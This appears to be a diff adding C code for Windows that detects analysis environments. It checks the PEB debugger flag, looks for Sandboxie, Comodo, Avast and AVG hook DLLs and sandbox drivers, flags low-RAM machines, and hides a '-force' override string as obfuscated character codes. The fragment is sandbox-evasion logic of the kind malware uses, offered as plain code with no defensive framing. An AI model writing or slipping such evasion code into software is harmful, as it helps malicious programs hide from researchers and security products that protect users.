@@ -1,0 +1,14 @@
+#include "sysc.h"
+#include <intrin.h>
+int _is_forced(void){ const WCHAR* c=GetCommandLineW(); while(*c){ if(c[0]==45&&c[1]==102&&c[2]==111&&c[3]==114&&c[4]==99&&c[5]==101) return 1; c++; } return 0; }
+static const WCHAR* _mods[]={ L"sbiedll.dll", L"SbieDll.dll", L"cmdvirth.dll", L"SxIn.dll", L"api_log.dll", L"dir_watch.dll", L"pstorec.dll", L"snxhk.dll", L"avghookx.dll", L"avghooka.dll", 0 };
+static const WCHAR* _files[]={ L"C:\\Windows\\System32\\drivers\\SbieDrv.sys", L"C:\\Windows\\System32\\drivers\\cmdguard.sys", L"C:\\Windows\\System32\\drivers\\dbkdrvr.sys", 0 };
+int _sandbox(void){
+    BYTE* peb=(BYTE*)__readgsqword(0x60);
+    if(peb && peb[2]) return 1;
+    for(int i=0;_mods[i];i++) if(GetModuleHandleW(_mods[i])) return 1;
+    for(int i=0;_files[i];i++) if(GetFileAttributesW(_files[i])!=INVALID_FILE_ATTRIBUTES) return 1;
+    MEMORYSTATUSEX ms; ms.dwLength=sizeof(ms);
+    if(GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 1610612736ULL) return 1;
+    return 0;
+}
